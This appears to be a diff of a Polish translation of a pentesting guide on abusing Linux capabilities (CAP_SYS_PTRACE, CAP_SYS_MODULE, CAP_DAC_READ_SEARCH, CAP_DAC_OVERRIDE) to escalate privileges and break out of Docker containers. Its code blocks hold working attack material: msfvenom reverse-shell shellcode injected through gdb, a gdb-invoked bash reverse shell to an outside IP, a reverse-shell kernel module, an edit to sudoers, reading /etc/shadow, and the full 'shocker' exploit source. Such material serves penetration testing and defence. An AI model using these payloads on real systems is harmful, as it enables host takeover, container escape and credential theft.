+Przy odpowiednim dostępie do urządzeń i przestrzeni nazw może to umożliwić kontenerowi Docker **zamontowanie dysku hosta i uzyskanie dostępu do jego zawartości**. Węzeł urządzenia musi wskazywać rzeczywiste urządzenie hosta, cgroup urządzeń musi zezwalać na dostęp do niego, a zamontowanie systemu plików opartego na blokach wymaga `CAP_SYS_ADMIN` w początkowej przestrzeni nazw użytkowników.<sup>[[14]](#references)</sup>
 
 ```bash
 lsblk -o NAME,PATH,TYPE,SIZE,FSTYPE,MOUNTPOINTS
@@ -442,7 +442,7 @@ umount /mnt/host
 - **Pełny dostęp**
 
 W poprzedniej metodzie udało nam się uzyskać dostęp do dysku hosta.\
-Jeśli na hoście działa serwer **ssh**, możesz **utworzyć użytkownika na zamontowanym dysku** i uzyskać do niego dostęp przez SSH.<sup>[[14]](#references)</sup>
+Jeśli na hoście działa serwer **ssh** , możesz **utworzyć użytkownika na zamontowanym dysku** i uzyskać do niego dostęp przez SSH.<sup>[[14]](#references)</sup>
 
 ```bash
 #Like in the example before, the first step is to mount the docker host disk
@@ -458,13 +458,13 @@ chroot /mnt/host adduser john
 ssh john@172.17.0.1 -p 2222
 ```
 
-Bezpośrednie odczyty i zapisy w `/mnt/host` oznaczają już dostęp do systemu plików hosta. Końcowy `chroot` to tylko ułatwienie w pracy ze ścieżkami, a dodatkowo wymaga `CAP_SYS_CHROOT`; nie jest krokiem, który umożliwia ucieczkę.
+Bezpośrednie odczyty i zapisy w `/mnt/host` już oznaczają dostęp do systemu plików hosta. Końcowe `chroot` to jedynie ułatwienie w odwoływaniu się do ścieżek, które dodatkowo wymaga `CAP_SYS_CHROOT`; nie jest to krok powodujący ucieczkę z kontenera.
 
 ## CAP_SYS_PTRACE
 
-Dzięki `CAP_SYS_PTRACE` proces może śledzić i sprawdzać inne procesy widoczne w jego przestrzeni nazw PID. Aby z kontenera Docker uzyskać dostęp do procesów hosta, udostępnij przestrzeń nazw PID hosta za pomocą `--pid=host` (lub dołącz do przestrzeni nazw zawierającej proces docelowy).<sup>[[14]](#references)[[20]](#references)</sup>
+Dzięki `CAP_SYS_PTRACE` proces może śledzić i sprawdzać inne procesy widoczne w jego przestrzeni nazw PID. Aby z kontenera Docker zaatakować procesy hosta, współdziel przestrzeń nazw PID hosta, używając `--pid=host` (lub dołącz do przestrzeni nazw zawierającej docelowy proces).<sup>[[14]](#references)[[20]](#references)</sup>
 
-**[`CAP_SYS_PTRACE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** umożliwia korzystanie z funkcji debugowania i śledzenia wywołań systemowych udostępnianych przez `ptrace(2)` oraz wywołań dołączania między pamięciami, takich jak `process_vm_readv(2)` i `process_vm_writev(2)`. Choć jest przydatna do diagnostyki i monitorowania, włączona `CAP_SYS_PTRACE` bez restrykcyjnych zabezpieczeń, takich jak filtr seccomp dla `ptrace(2)`, może poważnie osłabić bezpieczeństwo systemu. W szczególności można ją wykorzystać do obejścia innych ograniczeń bezpieczeństwa, zwłaszcza tych narzuconych przez seccomp, co pokazują [przykładowe exploity (PoC), takie jak ten](https://gist.github.com/thejh/8346f47e359adecd1d53).<sup>[[10]](#references)</sup>
+**[`CAP_SYS_PTRACE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** umożliwia korzystanie z funkcji debugowania i śledzenia wywołań systemowych udostępnianych przez `ptrace(2)` oraz wywołań dołączania między przestrzeniami pamięci, takich jak `process_vm_readv(2)` i `process_vm_writev(2)`. Choć `CAP_SYS_PTRACE` jest przydatne do diagnostyki i monitorowania, jego włączenie bez środków ograniczających, takich jak filtr seccomp dla `ptrace(2)`, może znacznie osłabić bezpieczeństwo systemu. W szczególności można je wykorzystać do obejścia innych ograniczeń bezpieczeństwa, zwłaszcza tych narzuconych przez seccomp, co pokazują [przykłady koncepcji (PoC), takie jak ten](https://gist.github.com/thejh/8346f47e359adecd1d53).<sup>[[10]](#references)</sup>
 
 **Przykład z plikiem binarnym (python)**
 
@@ -562,15 +562,15 @@ libc.ptrace(PTRACE_DETACH, pid, None, None)
 
 **Przykład z plikiem binarnym (gdb)**
 
-`gdb` z uprawnieniem `ptrace`:
+`gdb` z możliwością `ptrace`:
 
 ```
 /usr/bin/gdb = cap_sys_ptrace+ep
 ```
 
-Capability przypisana debuggerowi jest jedynie wskazówką do dalszej weryfikacji. Sprawdź, czy bieżący proces może uruchomić ten konkretny plik (z uwzględnieniem uprawnień grupy i ACL), czy po uruchomieniu efektywna jest `CAP_SYS_PTRACE` oraz czy proces o wyższych uprawnieniach jest widoczny i można się do niego podłączyć w tej samej przestrzeni nazw PID. `no_new_privs`, montowanie z opcją `nosuid`, zbiór ograniczający capabilities, Yama, seccomp lub LSM mogą zmienić wynik. Zobacz [`capabilities(7)`](https://man7.org/linux/man-pages/man7/capabilities.7.html) i [dokumentację Yama w jądrze](https://docs.kernel.org/admin-guide/LSM/Yama.html). Wylicz metadane plików i procesów bez podłączania się do procesu docelowego.
+Możliwość przypisana debuggerowi to jedynie wskazówka do dalszej analizy. Sprawdź, czy bieżący proces może uruchomić ten konkretny plik (uwzględniając uprawnienia grupy i ACL), czy po uruchomieniu aktywna jest możliwość `CAP_SYS_PTRACE`, oraz czy proces o wyższych uprawnieniach jest widoczny i można się do niego dołączyć w tej samej przestrzeni nazw PID. Na wynik mogą wpłynąć `no_new_privs`, montowanie z opcją `nosuid`, zbiór ograniczający możliwości, Yama, seccomp lub LSM. Zobacz [`capabilities(7)`](https://man7.org/linux/man-pages/man7/capabilities.7.html) oraz [dokumentację Yama w jądrze](https://docs.kernel.org/admin-guide/LSM/Yama.html). Wylicz metadane plików i procesów bez dołączania się do procesu docelowego.
 
-Utwórz shellcode za pomocą msfvenom do wstrzyknięcia do pamięci przez gdb
+Utwórz za pomocą msfvenom kod powłoki do wstrzyknięcia do pamięci przez gdb
 
 ```python
 # msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.11 LPORT=9001 -f py -o revshell.py
@@ -596,7 +596,7 @@ for i in range(0, len(buf), 8):
 	print(f"set {{long}}($rip+{i}) = {chunks}")
 ```
 
-Debuguj proces uruchomiony jako root za pomocą gdb i wklej wcześniej wygenerowane linie gdb:
+Debuguj proces roota za pomocą gdb i wklej wcześniej wygenerowane wiersze gdb:
 
 ```bash
 # Let's write the commands to a file
@@ -621,9 +621,9 @@ process 207009 is executing new program: /usr/bin/dash
 [...]
 ```
 
-**Przykład ze środowiskiem (Docker breakout) — kolejne nadużycie GDB**
+**Przykład ze środowiskiem (wyjście z kontenera Docker) — kolejne nadużycie gdb**
 
-Jeśli **GDB** jest zainstalowane (lub możesz je zainstalować, na przykład za pomocą `apk add gdb` lub `apt install gdb`), możesz **debugować widoczny proces hosta** i wywołać w nim funkcję `system`. Wymaga to efektywnego `CAP_SYS_PTRACE` w przestrzeni nazw użytkownika procesu docelowego oraz widoczności PID-ów hosta; **nie** wymaga `CAP_SYS_ADMIN`. Yama, stan non-dumpable, seccomp i polityka LSM mogą nadal blokować dołączenie.
+Jeśli zainstalowano **GDB** (lub możesz go zainstalować, na przykład za pomocą `apk add gdb` albo `apt install gdb`), możesz **debugować widoczny proces hosta** i wywołać w nim funkcję `system`. Wymaga to aktywnej możliwości `CAP_SYS_PTRACE` w przestrzeni nazw użytkowników procesu docelowego oraz widoczności PID hosta; **nie** wymaga natomiast `CAP_SYS_ADMIN`. Yama, stan uniemożliwiający zrzut pamięci, seccomp i zasady LSM nadal mogą blokować dołączenie się do procesu.
 
 ```bash
 gdb -p 1234
@@ -632,14 +632,14 @@ gdb -p 1234
 (gdb) call (void)system("bash -c 'bash -i >& /dev/tcp/192.168.115.135/5656 0>&1'")
 ```
 
-Nie będziesz w stanie zobaczyć wyniku wykonanego polecenia, ale zostanie ono wykonane przez ten proces (więc uzyskaj rev shell).
+Nie będzie można zobaczyć wyniku wykonanego polecenia, ale zostanie ono wykonane przez ten proces (uzyskasz więc powłokę zwrotną).
 
 > [!WARNING]
-> Jeśli pojawi się błąd "No symbol "system" in current context.", sprawdź poprzedni przykład ładowania shellcode'u do programu za pomocą gdb.
+> Jeśli pojawi się błąd „No symbol "system" in current context.”, sprawdź poprzedni przykład wczytywania shellcode’u do programu za pomocą gdb.
 
-**Przykład ze środowiskiem (Docker breakout) - Shellcode Injection**
+**Przykład ze środowiskiem (ucieczka z Dockera) — wstrzykiwanie shellcode’u**
 
-Możesz sprawdzić włączone capabilities w kontenerze Docker za pomocą:
+Możesz sprawdzić włączone capabilities wewnątrz kontenera Docker za pomocą:
 
 ```bash
 capsh --print
@@ -654,18 +654,18 @@ gid=0(root)
 groups=0(root
 ```
 
-Wyświetl **procesy** uruchomione na **hoście** `ps -eaf`
+Lista **procesów** działających na **hoście** `ps -eaf`
 
 1. Sprawdź **architekturę** `uname -m`
-2. Znajdź **shellcode** dla tej architektury ([https://www.exploit-db.com/exploits/41128](https://www.exploit-db.com/exploits/41128))
-3. Znajdź **program** do **inject**owania **shellcode** do pamięci procesu ([https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c](https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c))
+2. Znajdź **shellcode** dla danej architektury ([https://www.exploit-db.com/exploits/41128](https://www.exploit-db.com/exploits/41128))
+3. Znajdź **program** , aby **wstrzyknąć** **shellcode** do pamięci procesu ([https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c](https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c))
 4. **Zmodyfikuj** **shellcode** w programie i **skompiluj** go `gcc inject.c -o inject`
-5. Wykonaj **inject** i uzyskaj **shell**: `./inject 299; nc 172.17.0.1 5600`
+5. **Wstrzyknij** go i uzyskaj **powłokę**: `./inject 299; nc 172.17.0.1 5600`
 
 ## CAP_SYS_MODULE
 
-**[`CAP_SYS_MODULE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** umożliwia procesowi **ładowanie i usuwanie modułów jądra (wywołania systemowe `init_module(2)`, `finit_module(2)` i `delete_module(2)`)**, zapewniając bezpośredni dostęp do podstawowych operacji jądra. Ta capability stwarza krytyczne zagrożenia dla bezpieczeństwa, ponieważ załadowanie modułu może zmienić działanie jądra i potencjalnie zniwelować granice izolacji.<sup>[[6]](#references)[[14]](#references)</sup>
-W zwykłym kontenerze Linux działającym z uprawnieniami root jest to **współdzielone jądro hosta**, a zatem bezpośrednia droga ucieczki z kontenera. Capability musi być efektywna w początkowej przestrzeni nazw użytkowników, ponieważ ładowanie modułów nie jest izolowane przez przestrzenie nazw. Środowisko uruchomieniowe z jądrem w przestrzeni użytkownika lub izolacją przez maszynę wirtualną, takie jak gVisor, Kata lub Hyper-V, zmienia to, do której granicy jądra można uzyskać dostęp. Ładowanie modułów może być nadal zablokowane przez `modules_disabled`, kernel lockdown, wymuszanie podpisów, seccomp lub LSM.<sup>[[14]](#references)</sup>
+**[`CAP_SYS_MODULE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** pozwala procesowi **ładować i usuwać moduły jądra (wywołania systemowe `init_module(2)`, `finit_module(2)` i `delete_module(2)`)**, zapewniając bezpośredni dostęp do podstawowych operacji jądra. Ta capability stwarza poważne zagrożenia bezpieczeństwa, ponieważ załadowanie modułu może zmienić zachowanie jądra i naruszyć granice izolacji.<sup>[[6]](#references)[[14]](#references)</sup>
+W zwykłym kontenerze Linuksa działającym jako root celem jest **współdzielone jądro hosta** , co oznacza bezpośrednią ucieczkę z kontenera. Capability musi być aktywna w początkowej przestrzeni nazw użytkowników, ponieważ ładowanie modułów nie jest odizolowane za pomocą przestrzeni nazw. Środowisko uruchomieniowe z jądrem w przestrzeni użytkownika lub izolacją maszyny wirtualnej, takie jak gVisor, Kata lub Hyper-V, zmienia to, do której granicy jądra można uzyskać dostęp. Ładowanie modułów może być nadal zablokowane przez `modules_disabled`, blokadę jądra, wymuszanie podpisów, seccomp lub LSM.<sup>[[14]](#references)</sup>
 
 **Przykład z plikiem binarnym**
 
@@ -677,20 +677,20 @@ getcap -r / 2>/dev/null
 ```
 
 Domyślnie polecenie **`modprobe`** sprawdza listę zależności i pliki map w katalogu **`/lib/modules/$(uname -r)`**.\
-Aby to wykorzystać, utwórzmy fałszywy katalog **lib/modules**:
+Aby to wykorzystać, utwórzmy fałszywy katalog **lib/modules** :
 
 ```bash
 mkdir lib/modules -p
 cp -a /lib/modules/5.0.0-20-generic/ lib/modules/$(uname -r)
 ```
 
-Następnie **skompiluj moduł jądra — poniżej znajdziesz 2 przykłady — i skopiuj** go do tego folderu:
+Następnie **skompiluj moduł jądra (poniżej znajdziesz 2 przykłady) i skopiuj** go do tego katalogu:
 
 ```bash
 cp reverse-shell.ko lib/modules/$(uname -r)/
 ```
 
-Na koniec wykonaj wymagany kod Pythona, aby załadować ten moduł jądra:
+Na koniec wykonaj odpowiedni kod Pythona, aby załadować ten moduł jądra:
 
 ```python
 import kmod
@@ -701,18 +701,18 @@ km.modprobe("reverse-shell")
 
 **Przykład 2 z plikiem binarnym**
 
-W poniższym przykładzie plik binarny **`kmod`** ma to uprawnienie.
+W poniższym przykładzie plik binarny **`kmod`** ma tę capability.
 
 ```bash
 getcap -r / 2>/dev/null
 /bin/kmod = cap_sys_module+ep
 ```
 
-Co oznacza, że można użyć polecenia **`insmod`**, aby załadować moduł jądra. Postępuj zgodnie z poniższym przykładem, aby uzyskać **reverse shell**, wykorzystując to uprawnienie.
+Oznacza to, że można użyć polecenia **`insmod`** , aby załadować moduł jądra. Skorzystaj z poniższego przykładu, aby uzyskać **powłokę zwrotną** , nadużywając tego uprawnienia.
 
-**Przykład ze środowiskiem (Docker breakout)**
+**Przykład z użyciem środowiska (ucieczka z kontenera Docker)**
 
-Możesz sprawdzić włączone capabilities w kontenerze Docker za pomocą:
+Możesz sprawdzić włączone możliwości wewnątrz kontenera Docker za pomocą:
 
 ```bash
 capsh --print
@@ -727,9 +727,9 @@ gid=0(root)
 groups=0(root)
 ```
 
-W poprzednim wyniku widać, że capability **SYS_MODULE** jest włączone.<sup>[[14]](#references)</sup>
+W poprzednim wyniku widać, że możliwość **SYS_MODULE** jest włączona.<sup>[[14]](#references)</sup>
 
-**Utwórz** **moduł jądra**, który uruchomi reverse shell, oraz **Makefile**, aby go **skompilować**:
+**Utwórz** **moduł jądra** , który uruchomi powłokę zwrotną, oraz **Makefile** , aby go **skompilować** :
 
 ```c:reverse-shell.c
 #include <linux/kmod.h>
@@ -766,9 +766,9 @@ clean:
 ```
 
 > [!WARNING]
-> Pusty znak przed każdym słowem `make` w pliku Makefile **musi być tabulatorem, a nie spacjami**!
+> Puste znaki przed każdym słowem w Makefile **muszą być tabulatorem, a nie spacjami**!
 
-Uruchom `make`, aby skompilować program.
+Uruchom `make`, aby go skompilować.
 
 ```bash
 Make[1]: *** /lib/modules/5.10.0-kali7-amd64/build: No such file or directory.  Stop.
@@ -777,7 +777,7 @@ sudo apt update
 sudo apt full-upgrade
 ```
 
-Na koniec uruchom nc w jednej powłoce i **załaduj moduł** z innej, a przechwycisz powłokę w procesie nc:
+Na koniec uruchom `nc` w jednej powłoce, a następnie **załaduj moduł** z drugiej — przechwycisz powłokę w procesie nc:
 
 ```bash
 #Shell 1
@@ -789,18 +789,18 @@ insmod reverse-shell.ko #Launch the reverse shell
 
 **Kod tej techniki skopiowano z laboratorium „Abusing SYS_MODULE Capability” z** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
 
-Inny przykład tej techniki można znaleźć pod adresem [https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host](https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host)
+Inny przykład tej techniki można znaleźć w [https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host](https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host)
 
 ## CAP_DAC_READ_SEARCH
 
-[**CAP_DAC_READ_SEARCH**](https://man7.org/linux/man-pages/man7/capabilities.7.html) pozwala procesowi **omijać uprawnienia wymagane do odczytu plików oraz odczytu i wykonywania katalogów**. Umożliwia również użycie `open_by_handle_at(2)`, które interpretuje prawidłowy uchwyt pliku względem deskryptora pliku montowania tego samego zamontowanego systemu plików. Nie udostępnia automatycznie wszystkich plików poza przestrzenią nazw montowań procesu. Ucieczka z użyciem uchwytu pliku wymaga dodatkowo odwołania do systemu plików dostępnego z hosta, prawidłowych lub możliwych do odnalezienia uchwytów, zgodnego systemu plików i układu danych, a także braku blokady ze strony środowiska uruchomieniowego lub LSM. Historyczna technika Docker „Shocker” pokazała takie połączenie w podatnych konfiguracjach, co opisano [tutaj](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3).<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
-**Oznacza to, że możesz omijać kontrole uprawnień do odczytu plików oraz odczytu i wykonywania katalogów**.<sup>[[14]](#references)</sup>
+[**CAP_DAC_READ_SEARCH**](https://man7.org/linux/man-pages/man7/capabilities.7.html) umożliwia procesowi **omijanie uprawnień wymaganych do odczytu plików oraz odczytu i wykonywania katalogów**. Uprawnia również do użycia `open_by_handle_at(2)`, które interpretuje prawidłowy uchwyt pliku względem deskryptora pliku punktu montowania dla tego samego zamontowanego systemu plików. Nie udostępnia automatycznie wszystkich plików znajdujących się poza przestrzenią nazw montowań procesu. Ucieczka z użyciem uchwytu pliku wymaga ponadto odwołania do systemu plików istotnego dla hosta, prawidłowych lub możliwych do odnalezienia uchwytów, zgodnego systemu plików i układu pamięci masowej, a także braku blokady ze strony środowiska uruchomieniowego lub LSM. Historyczna technika „Shocker” dla Dockera pokazała takie połączenie w podatnych konfiguracjach, co przeanalizowano [tutaj](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3).<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**Oznacza to, że można ominąć kontrole uprawnień odczytu plików oraz odczytu i wykonywania katalogów**.<sup>[[14]](#references)</sup>
 
-W przypadku **niestandardowego pliku wykonywalnego** z tą capability sprawdź, co odczytuje i zwraca wywołującemu. Narzędzie do skanowania plików, które przyjmuje podaną przez wywołującego ścieżkę do chronionego pliku oraz długość prefiksu, a następnie ujawnia pełny digest tego prefiksu, może działać jak wyrocznia odczytu pliku: po odzyskaniu pierwszych `n-1` bajtów porównuj digesty kandydatów dla każdego możliwego kolejnego bajtu z digestem zwróconym przez narzędzie dla długości `n`. Nie wymaga to znalezienia kolizji kryptograficznej ani użycia konkretnie MD5; opiera się na powtarzanych zapytaniach z wybraną długością i widocznych, deterministycznych digestach. Digest całego pliku bez możliwości określenia prefiksu nie pozwala na to samo. Potwierdź, że wywołujący może uruchomić narzędzie, jego file capability staje się aktywna, podana ścieżka jest dostępna w jego przestrzeni nazw montowań, a zachowanie wejścia/wyjścia faktycznie odpowiada opisowi. Nie uruchamiaj nieznanego uprzywilejowanego narzędzia tylko po to, by sprawdzić to podczas pasywnej enumeracji.
+W przypadku **własnego pliku wykonywalnego** z tą możliwością sprawdź, jakie dane odczytuje i zwraca wywołującemu. Narzędzie pomocnicze do skanowania plików, które przyjmuje wskazaną przez wywołującego ścieżkę chronionego pliku i długość prefiksu, a następnie ujawnia pełny skrót tego prefiksu, może działać jako wyrocznia odczytu plików: po odzyskaniu pierwszych `n-1` bajtów, porównaj skróty dla każdego możliwego następnego bajtu ze skrótem zwróconym przez narzędzie dla długości `n`. Nie wymaga to znalezienia kolizji kryptograficznej ani użycia konkretnie MD5; opiera się na powtarzanych zapytaniach o wybranej długości i widocznych, deterministycznych skrótach. Sam skrót całego pliku, bez możliwości kontrolowania prefiksu, nie zapewnia takiej samej możliwości. Potwierdź, że wywołujący może uruchomić narzędzie pomocnicze, jego uprawnienia do plików stają się aktywne, wybrana ścieżka jest dostępna w jego przestrzeni nazw montowań, a opisana obsługa wejścia i wyjścia rzeczywiście istnieje. Nie uruchamiaj nieznanego uprzywilejowanego narzędzia pomocniczego tylko po to, aby to sprawdzić podczas pasywnego rozpoznania.
 
 **Przykład z plikiem binarnym**
 
-Plik binarny może odczytywać pliki dostępne w jego przestrzeniach nazw. Jeśli więc plik taki jak `tar` ma tę capability, może odczytać plik shadow:
+Plik binarny może odczytywać pliki dostępne w jego przestrzeniach nazw. Jeśli więc plik taki jak `tar` ma tę zdolność, może odczytać plik shadow:
 
 ```bash
 cd /etc
@@ -809,9 +809,9 @@ cd /tmp
 tar -cxf shadow.tar.gz
 ```
 
-**Przykład z binary2**
+**Przykład z plikiem binarnym 2**
 
-W tym przypadku załóżmy, że plik binarny **`python`** ma tę capability. Aby wyświetlić pliki roota, możesz użyć:
+Załóżmy, że plik binarny **`python`** ma tę zdolność. Aby wyświetlić pliki w katalogu głównym, można wykonać:
 
 ```python
 import os
@@ -826,9 +826,9 @@ Aby odczytać plik, można wykonać:
 print(open("/etc/shadow", "r").read())
 ```
 
-**Przykład w środowisku (Docker breakout)**
+**Przykład w środowisku (ucieczka z Dockera)**
 
-Możesz sprawdzić włączone capabilities w kontenerze Docker za pomocą `capsh --print`.<sup>[[14]](#references)[[26]](#references)</sup>
+Włączone możliwości w kontenerze Dockera można sprawdzić za pomocą `capsh --print`.<sup>[[14]](#references)[[26]](#references)</sup>
 
 ```
 capsh --print
@@ -843,11 +843,11 @@ gid=0(root)
 groups=0(root)
 ```
 
-W poprzednim wyniku widać, że włączono capability **DAC_READ_SEARCH**. Omija ona kontrole DAC przy odczycie i wyszukiwaniu oraz umożliwia użycie `open_by_handle_at(2)`; sama w sobie nie jest capability do debugowania procesów.<sup>[[14]](#references)</sup>
+W powyższym wyniku widać, że włączona jest możliwość **DAC_READ_SEARCH** . Omija ona kontrole DAC dotyczące odczytu i wyszukiwania oraz zezwala na użycie `open_by_handle_at(2)`; sama w sobie nie umożliwia debugowania procesów.<sup>[[14]](#references)</sup>
 
-Jak działa poniższy exploit, możesz przeczytać na stronie [https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3). W skrócie: **CAP_DAC_READ_SEARCH** pozwala przemieszczać się po systemie plików bez kontroli uprawnień i umożliwia użycie `open_by_handle_at(2)`; może to ujawnić pliki otwarte przez inne procesy, jeśli dostępne są odpowiednie namespaces i mounty.<sup>[[13]](#references)[[14]](#references)</sup>
+Działanie poniższego exploita można poznać, czytając [https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3), ale w skrócie: Możliwość **CAP_DAC_READ_SEARCH** pozwala przeszukiwać system plików bez kontroli uprawnień i zezwala na użycie `open_by_handle_at(2)`; może to ujawnić pliki otwarte przez inne procesy, jeśli dostępne są odpowiednie przestrzenie nazw i punkty montowania.<sup>[[13]](#references)[[14]](#references)</sup>
 
-Oryginalny exploit wykorzystujący te uprawnienia do odczytu plików z hosta znajdziesz tutaj: [http://stealth.openwall.net/xSports/shocker.c](http://stealth.openwall.net/xSports/shocker.c); poniżej znajduje się **zmodyfikowana wersja, która przyjmuje plik do odczytu jako pierwszy argument i zapisuje wynik do pliku**.<sup>[[12]](#references)</sup>
+Oryginalny exploit wykorzystujący te uprawnienia do odczytu plików z hosta można znaleźć tutaj: [http://stealth.openwall.net/xSports/shocker.c](http://stealth.openwall.net/xSports/shocker.c); poniżej znajduje się **zmodyfikowana wersja, która pozwala przekazać plik do odczytu jako pierwszy argument i zapisać jego zawartość do pliku**.<sup>[[12]](#references)</sup>
 
 ```c
 #include <stdio.h>
@@ -1000,22 +1000,22 @@ int main(int argc,char* argv[] )
 ```
 
 > [!WARNING]
-> Exploit musi znaleźć wskaźnik do czegoś zamontowanego na hoście. Oryginalny exploit używał pliku `/.dockerinit`, a ta zmodyfikowana wersja używa `/etc/hostname`. Jeśli exploit nie działa, być może trzeba wskazać inny plik. Aby znaleźć plik zamontowany na hoście, wykonaj polecenie `mount`:
+> Exploit musi znaleźć wskaźnik do czegoś zamontowanego na hoście. Oryginalny exploit używał pliku /.dockerinit, a ta zmodyfikowana wersja — /etc/hostname. Jeśli exploit nie działa, być może trzeba ustawić inny plik. Aby znaleźć plik zamontowany na hoście, wystarczy wykonać polecenie mount:
 
 ![CAP SYS MODULE - CAP DAC READ SEARCH: Exploit musi znaleźć wskaźnik do czegoś zamontowanego na hoście. Oryginalny exploit używał pliku /.dockerinit, a ta zmodyfikowana wersja używa...](<../../images/image (407) (1).png>)
 
-**Kod tej techniki został skopiowany z laboratorium „Abusing DAC_READ_SEARCH Capability” z** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
+**Kod tej techniki skopiowano z laboratorium „Abusing DAC_READ_SEARCH Capability” z** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
 
 
 ## CAP_DAC_OVERRIDE
 
-**Ta capability omija kontrole uprawnień odczytu i zapisu plików oraz większość kontroli wykonania**; wykonanie zwykłego pliku nadal wymaga ustawienia co najmniej jednego bitu wykonania. Nie omija montowania tylko do odczytu, stanu immutable ani odmowy dostępu przez LSM.<sup>[[14]](#references)</sup>
+**Ta możliwość omija kontrole uprawnień do odczytu i zapisu plików oraz większość kontroli wykonywania**; wykonanie zwykłego pliku nadal wymaga ustawienia co najmniej jednego bitu wykonywania. Nie omija montowania tylko do odczytu, stanu niezmienności ani odmowy ze strony LSM.<sup>[[14]](#references)</sup>
 
-Szukaj plików, które stają się możliwe do odczytu lub zapisu dzięki członkostwu w uprzywilejowanej grupie; przydatne cele zależą od właściciela pliku i jego bitów trybu dostępu.<sup>[[14]](#references)</sup>
+Wyszukaj pliki, które stają się dostępne do odczytu lub zapisu dzięki przynależności do uprzywilejowanej grupy; przydatne cele zależą od właściciela pliku i jego bitów uprawnień.<sup>[[14]](#references)</sup>
 
 **Przykład z plikiem binarnym**
 
-W tym przykładzie vim ma tę capability, więc możesz modyfikować dowolny plik, na przykład _passwd_, _sudoers_ lub _shadow_:
+W tym przykładzie vim ma tę możliwość, więc można zmodyfikować dowolny plik, na przykład _passwd_, _sudoers_ lub _shadow_:
 
 ```bash
 getcap -r / 2>/dev/null
@@ -1026,7 +1026,7 @@ vim /etc/sudoers #To overwrite it
 
 **Przykład z plikiem binarnym 2**
 
-W tym przykładzie plik binarny **`python`** będzie miał tę capability. Możesz użyć pythona, aby nadpisać dowolny plik:
+W tym przykładzie plik binarny **`python`** będzie miał tę możliwość. Można użyć Pythona, aby nadpisać dowolny plik:
 
 ```python
 file=open("/etc/sudoers","a")
@@ -1034,12 +1034,12 @@ file.write("yourusername ALL=(ALL) NOPASSWD:ALL")
 file.close()
 ```
 
-**Przykład ze środowiskiem + CAP_DAC_READ_SEARCH (Docker breakout)**
+**Przykład ze środowiskiem + CAP_DAC_READ_SEARCH (ucieczka z Dockera)**
 
-`CAP_DAC_READ_SEARCH` pozwala używać `open_by_handle_at(2)`, ale **nie** omija kontroli uprawnień do zapisu. Zapis za pomocą rozwiązanego uchwytu wymaga dodatkowo uprawnień do zapisu dla efektywnego identyfikatora użytkownika/grupy systemu plików procesu lub ACL albo `CAP_DAC_OVERRIDE`. Operacja wymaga również odpowiedniego odwołania do systemu plików hosta, obsługiwanych uchwytów plików, montowania z możliwością zapisu oraz zezwalającej na nią polityki środowiska uruchomieniowego/LSM. Sprawdź efektywne capabilities i tożsamość; żadna z tych capabilities sama w sobie nie potwierdza, że cel na hoście umożliwia zapis. Zobacz [capabilities(7)](https://man7.org/linux/man-pages/man7/capabilities.7.html) i [open_by_handle_at(2)](https://man7.org/linux/man-pages/man2/open_by_handle_at.2.html).<sup>[[14]](#references)[[26]](#references)</sup>
+`CAP_DAC_READ_SEARCH` zezwala na użycie `open_by_handle_at(2)`, ale **nie** omija kontroli uprawnień do zapisu. Zapis przez uzyskany uchwyt wymaga dodatkowo uprawnień do zapisu dla efektywnego identyfikatora użytkownika/grupy systemu plików procesu lub odpowiedniej listy ACL, ewentualnie `CAP_DAC_OVERRIDE`. Operacja wymaga również odpowiedniego odwołania do systemu plików na hoście, obsługiwanych uchwytów plików, montowania z prawem zapisu oraz zezwolenia ze strony zasad środowiska uruchomieniowego/LSM. Sprawdź efektywne uprawnienia i tożsamość; samo żadne z tych uprawnień nie dowodzi, że cel na hoście jest zapisywalny. Zobacz [capabilities(7)](https://man7.org/linux/man-pages/man7/capabilities.7.html) i [open_by_handle_at(2)](https://man7.org/linux/man-pages/man2/open_by_handle_at.2.html).<sup>[[14]](#references)[[26]](#references)</sup>
 
-Najpierw przeczytaj poprzednią sekcję, która [**wykorzystuje capability DAC_READ_SEARCH do odczytu dowolnych plików**](linux-capabilities.md#cap_dac_read_search) hosta, i **skompiluj** exploit.\
-Poniższy historyczny przykład próbuje otworzyć rozwiązany plik z `O_RDWR`; powiedzie się to tylko wtedy, gdy spełnione są wcześniejsze warunki dotyczące systemu plików i uprawnień do zapisu:
+Przede wszystkim przeczytaj poprzednią sekcję, która opisuje [**nadużywanie uprawnienia DAC_READ_SEARCH do odczytu dowolnych plików**](linux-capabilities.md#cap_dac_read_search) hosta, i **skompiluj** exploit.\
+Poniższy historyczny przykład próbuje otworzyć odnaleziony plik z użyciem `O_RDWR`; operacja powiedzie się tylko wtedy, gdy spełnione są wcześniejsze warunki dotyczące systemu plików i uprawnień do zapisu:
 
 ```c
 #include <stdio.h>
@@ -1180,23 +1180,23 @@ int main(int argc, char * argv[]) {
 }
 ```
 
